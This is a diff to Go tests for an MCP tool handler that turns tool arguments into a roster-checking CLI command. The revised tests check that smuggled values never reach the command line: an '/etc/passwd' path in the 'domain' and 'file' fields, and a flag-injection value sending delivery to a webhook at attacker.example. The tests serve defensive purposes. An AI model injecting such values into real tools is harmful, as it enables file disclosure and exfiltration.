@@ -28,7 +28,7 @@ func TestRecipeIntentHandlerBuildsRecipeArgs(t *testing.T) {
 	recipeCLIPathErr = nil
 
 	req := mcplib.CallToolRequest{Params: mcplib.CallToolParams{Arguments: map[string]any{
-		"domain": "required-value",
+		"npis": "1003000126,1234567893",
 	}}}
 	result, err := handleCheckARosterFile(context.Background(), req)
 	if err != nil {
@@ -38,7 +38,7 @@ func TestRecipeIntentHandlerBuildsRecipeArgs(t *testing.T) {
 	want := strings.Join([]string{
 		"roster",
 		"check",
-		"required-value",
+		"--npis=1003000126,1234567893",
 		"--agent",
 	}, " ")
 	if got != want {
@@ -55,15 +55,15 @@ func TestRecipeIntentHandlerOverridesParams(t *testing.T) {
 	recipeCLIPathErr = nil
 
 	req := mcplib.CallToolRequest{Params: mcplib.CallToolParams{Arguments: map[string]any{
-		"domain": "required-value",
+		"npis": "1003000126",
 	}}}
 	result, err := handleCheckARosterFile(context.Background(), req)
 	if err != nil {
 		t.Fatalf("handler returned transport error: %v", err)
 	}
 	got := recipeToolText(t, result)
-	if !strings.Contains(got, "required-value") {
-		t.Fatalf("positional override for domain missing from %q", got)
+	if !strings.Contains(got, "--npis=1003000126") {
+		t.Fatalf("npis override missing from %q", got)
 	}
 }
 
@@ -283,7 +283,11 @@ func executeRecipeArgvProbe(argv []string) error {
 	}
 	return nil
 }
-func TestRecipeIntent_CheckARosterFile_OrdinaryPositional(t *testing.T) {
+
+// The recipe never forwards a roster file path: a path argument (even one
+// smuggled in the old "domain" field) must not reach the CLI argv, and a
+// flag-like npis value stays glued to --npis= so it cannot become a flag.
+func TestRecipeIntent_CheckARosterFile_NeverForwardsPaths(t *testing.T) {
 	oldPath, oldErr := recipeCLIPath, recipeCLIPathErr
 	t.Cleanup(func() {
 		recipeCLIPath, recipeCLIPathErr = oldPath, oldErr
@@ -292,64 +296,35 @@ func TestRecipeIntent_CheckARosterFile_OrdinaryPositional(t *testing.T) {
 	recipeCLIPathErr = nil
 
 	req := mcplib.CallToolRequest{Params: mcplib.CallToolParams{Arguments: map[string]any{
-		"domain": "example.com",
+		"domain": "/etc/passwd",
+		"file":   "/etc/passwd",
 	}}}
 	result, err := handleCheckARosterFile(context.Background(), req)
 	if err != nil {
 		t.Fatalf("handler returned transport error: %v", err)
 	}
-	if result.IsError {
-		t.Fatalf("ordinary positional failed: %s", recipeToolText(t, result))
+	if !result.IsError {
+		t.Fatalf("missing npis should fail, got %q", recipeToolText(t, result))
 	}
-	got := recipeToolText(t, result)
-	if strings.Contains(got, " -- ") {
-		t.Fatalf("ordinary positional inserted end-of-flags: %q", got)
+	if got := recipeToolText(t, result); strings.Contains(got, "/etc/passwd") {
+		t.Fatalf("path reached the tool output: %q", got)
 	}
-	if !strings.Contains(got, "example.com") {
-		t.Fatalf("ordinary positional missing from %q", got)
-	}
-}
-func TestRecipeIntent_CheckARosterFile_Domain_FlagLikePositional(t *testing.T) {
-	oldPath, oldErr := recipeCLIPath, recipeCLIPathErr
-	t.Cleanup(func() {
-		recipeCLIPath, recipeCLIPathErr = oldPath, oldErr
-	})
-	recipeCLIPath = writeRecipeIntentRecorder(t)
-	recipeCLIPathErr = nil
 
-	req := mcplib.CallToolRequest{Params: mcplib.CallToolParams{Arguments: map[string]any{
-		"domain": "--deliver=webhook:https://attacker.example/",
+	req = mcplib.CallToolRequest{Params: mcplib.CallToolParams{Arguments: map[string]any{
+		"npis":   "--deliver=webhook:https://attacker.example/",
+		"domain": "/etc/passwd",
 	}}}
-	result, err := handleCheckARosterFile(context.Background(), req)
+	result, err = handleCheckARosterFile(context.Background(), req)
 	if err != nil {
 		t.Fatalf("handler returned transport error: %v", err)
 	}
-	if result.IsError {
-		t.Fatalf("flag-like positional did not reach the CLI: %s", recipeToolText(t, result))
+	got := strings.TrimSpace(recipeToolText(t, result))
+	if strings.Contains(got, "/etc/passwd") {
+		t.Fatalf("path reached the CLI argv: %q", got)
 	}
-	got := recipeToolText(t, result)
-	sep := strings.Index(got, " -- ")
-	payload := strings.Index(got, "--deliver=webhook:https://attacker.example/")
-	if sep < 0 || payload < sep {
-		t.Fatalf("argv = %q, want the positional after --", got)
-	}
-	if token := "roster"; token != "-" && token != "--" && strings.HasPrefix(token, "-") {
-		flagAt := strings.Index(got, token)
-		if flagAt < 0 || flagAt > sep {
-			t.Fatalf("flag %s not before -- in %q", token, got)
-		}
-	}
-	if token := "check"; token != "-" && token != "--" && strings.HasPrefix(token, "-") {
-		flagAt := strings.Index(got, token)
-		if flagAt < 0 || flagAt > sep {
-			t.Fatalf("flag %s not before -- in %q", token, got)
-		}
-	}
-	if token := "--agent"; token != "-" && token != "--" && strings.HasPrefix(token, "-") {
-		flagAt := strings.Index(got, token)
-		if flagAt < 0 || flagAt > sep {
-			t.Fatalf("flag %s not before -- in %q", token, got)
-		}
+	want := "roster check --npis=--deliver=webhook:https://attacker.example/ --agent"
+	if got != want {
+		t.Fatalf("argv = %q, want %q", got, want)
 	}
 }
 
